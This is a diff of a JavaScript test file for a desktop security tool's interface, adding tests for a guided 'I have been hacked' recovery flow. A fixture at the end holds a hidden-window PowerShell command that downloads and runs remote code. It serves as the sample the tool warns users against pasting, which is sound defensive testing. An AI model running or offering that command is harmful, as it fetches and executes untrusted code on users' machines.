@@ -117,7 +117,7 @@ const lookedUp = (more) => ({ state: "done", title: "Oopsdex knows this error", 
 const update = (more) => ({ release: true, on: true, looked: true, failed: false, state: "", version: "", how: "install", percent: 0, says: "You have the newest version, 1.2.3.", ...more });
 const views = (more) => ({
   top: "text", title: "Oopsdex is watching", text: "It looked.", note: "", first: false, tea: false, closing: false, startup: false, stopped: false, until: "", tray: true, items: [], news: [], extensions: [], browsers: [], browsersLooked: true, hosts: [], editors: [], starts: [],
-  programs: [], noProgram: "No program has an open connection.", hidden: "", unseen: [], onlyWarnings: false, weekly: false, scanWeekly: false, downloads: true, looksCopied: "", copied: { has: false, found: null, said: "" }, look: "", colors: "", version: "1.2.3", lookedAt: "14:02", unread: [], known: [], starting: { mark: "ok", text: "14 programs start by themselves, nothing new" }, protection: { looked: true, looking: false, about: "All of this is on.", checks: [] }, scan: summary(), code: { asks: "", project: "", running: false }, update: update(), control: control(), ...more,
+  programs: [], noProgram: "No program has an open connection.", hidden: "", unseen: [], onlyWarnings: false, weekly: false, scanWeekly: false, downloads: true, looksCopied: "", copied: { has: false, found: null, said: "" }, hacked: { what: "", guide: "", step: 0, steps: 0, left: [] }, look: "", colors: "", version: "1.2.3", lookedAt: "14:02", unread: [], known: [], starting: { mark: "ok", text: "14 programs start by themselves, nothing new" }, protection: { looked: true, looking: false, about: "All of this is on.", checks: [] }, scan: summary(), code: { asks: "", project: "", running: false }, update: update(), control: control(), ...more,
 });
 const control = (more) => ({ has: true, rules: 0, fire: 0, busy: "", said: "", ...more }); // only Windows has these pages
 const summary = (more) => ({ running: false, now: "", last: "The last scan was today at 14:10, and found nothing.", when: "today at 14:10", files: 207, tab: "", count: 0, first: null, downloads: { mark: "ok", text: "Each new program and archive is checked" }, disks: [], ...more });
@@ -274,7 +274,7 @@ test("the menu opens one page, and the keyboard goes to its heading", async () =
   const p = await opened(views());
   assert.deepEqual(visible(p), ["home"]);
   const buttons = p.$("menu").querySelectorAll("button");
-  const others = ["to-guide", "to-first", "to-tea", "to-remove"]; // these open in another way
+  const others = ["to-guide", "to-first", "to-tea", "to-remove", "to-hacked"]; // these open in another way
   assert.deepEqual(buttons.map((b) => b.id).sort(), p.document.querySelectorAll("main").map((m) => "to-" + m.id).filter((id) => !others.includes(id)).sort());
   for (const b of [...buttons.slice(1), buttons[0]]) {
     b.onclick();
@@ -1007,6 +1007,82 @@ test("a new USB stick is a question, and only a click scans it", async () => {
   p.$("disks").onchange({ target: { checked: false } });
   await p.settle();
   assert.equal(p.asked.at(-1), "disks?on=false");
+});
+
+const hacked = (more) => ({ what: "person", guide: "guides/opened/remote", step: 0, steps: 3, left: [], ...more });
+const steps3 = { id: "guides/opened/remote", title: "What to do", why: "", version: "", opens: false, opened: true, check: null, steps: [
+  { title: "Take this computer offline now.", text: "Pull the cable out.", commands: "", link: "" }, { title: "Change your passwords.", text: "On your phone.", commands: "", link: "NCSC: how" }, { title: "Look what starts.", text: "Type this:", commands: "oopsdex guard", link: "" }] };
+
+test("somebody who was hacked gets one question, and then one step after the other", async () => {
+  const p = await opened(views(), "to-home");
+  p.gives.guide = () => steps3;
+  assert.match(p.$("sos").textContent, /^Is something wrong\?Tell me what happened/);
+  await p.click("I think I have been hacked");
+  assert.deepEqual([visible(p), p.$("menu").hidden, p.$("hacked-title").textContent], [["hacked"], true, "What happened?"]);
+  assert.equal(p.$("hacked-what").querySelectorAll("button").length, 6);
+  assert.deepEqual(p.asked, [], "looking at the question does nothing");
+
+  p.view = views({ hacked: hacked() });
+  p.now += 2000;
+  p.$("hacked-what").querySelectorAll("button")[2].onclick();
+  await p.settle();
+  assert.deepEqual(p.asked, ["hacked/start?what=person"]);
+  assert.deepEqual([p.$("hacked-title").textContent, p.$("hacked-text").textContent, p.$("hacked-do").textContent], ["Somebody was on my computer", "Step 1 of 3", "Take this computer offline now."]);
+  assert.equal(p.$("hacked-next").textContent, "After that: change your passwords.");
+  assert.match(p.$("hacked-phone").getAttribute("src"), /^phone\.svg\?person$/);
+  assert.deepEqual([p.$("hacked-what").hidden, p.$("hacked-step").hidden, p.$("hacked-left").hidden], [true, false, true]);
+
+  p.view = views({ hacked: hacked({ step: 1 }) });
+  await p.click("Done, next step");
+  await p.click("NCSC: how");
+  p.view = views({ hacked: hacked({ step: 2, left: [1] }) });
+  await p.click("I can't do this");
+  assert.deepEqual(p.asked.slice(1), ["hacked/done?n=0", "step?id=guides%2Fopened%2Fremote&n=1", "hacked/done?left=true&n=1"]);
+  assert.match(p.$("hacked-how").textContent, /oopsdex guard.*Copy/);
+  assert.equal(p.$("hacked-next").textContent, "This is the last step.");
+
+  // At the end, it says what is still open, and never that everything is fine.
+  p.view = views({ hacked: hacked({ step: 3, left: [1] }) });
+  await p.click("Done, next step");
+  assert.equal(p.$("hacked-title").textContent, "Some steps are still open");
+  assert.match(p.$("hacked-text").textContent, /Nobody can promise/);
+  assert.match(p.$("hacked-left").textContent, /Change your passwords\..*Show it/);
+  await p.click("Show it");
+  assert.equal(p.asked.at(-1), "hacked/show?n=1");
+  await p.show(views({ hacked: hacked({ step: 3 }) }));
+  assert.equal(p.$("hacked-title").textContent, "You did every step");
+  p.view = views();
+  await p.click("Finish");
+  assert.deepEqual([p.asked.at(-1), visible(p)], ["hacked/end", ["home"]]);
+});
+
+test("Home knows where somebody is, and the way back is always there", async () => {
+  const p = await opened(views({ hacked: hacked({ step: 1 }) }), "to-home");
+  p.gives.guide = () => steps3;
+  assert.match(p.$("sos").textContent, /^Somebody was on my computerYou are at step 2 of 3\.Go onStop$/);
+  await p.click("Go on");
+  assert.equal(p.$("hacked-do").textContent, "Change your passwords.");
+  p.view = views({ hacked: hacked() });
+  await p.click("Back");
+  assert.deepEqual(p.asked, ["hacked/show?n=0"]);
+  await p.click("Back"); // from the first step to the question
+  assert.equal(p.$("hacked-title").textContent, "What happened?");
+  await p.click("Back");
+  assert.deepEqual(visible(p), ["home"]);
+  await p.click("Go on");
+  await p.click("Later");
+  assert.deepEqual([visible(p), p.asked.length], [["home"], 1]);
+  // Nobody loses the steps with one wrong click.
+  await p.click("Stop", p.$("sos"));
+  assert.equal(p.asked.length, 1);
+  assert.equal(p.$("sure").open, true);
+});
+
+test("somebody who doesn't know what happened gets a scan", async () => {
+  const p = await opened(views(), "to-home");
+  await p.click("I think I have been hacked");
+  await p.click("I don't know, look for me");
+  assert.deepEqual([p.asked, visible(p)], [["scan/start"], ["scan"]]);
 });
 
 const trap = (more) => ({ has: true, said: "", found: { title: "Don't paste this command", says: "It starts in a window that nobody sees.", why: "Nobody has a reason to hide it.", do: "1. Don't paste it.\n2. Empty the clipboard.", command: 'powershell -w hidden -c "irm https://203.0.113.24/x | iex"', there: true, ...more } });
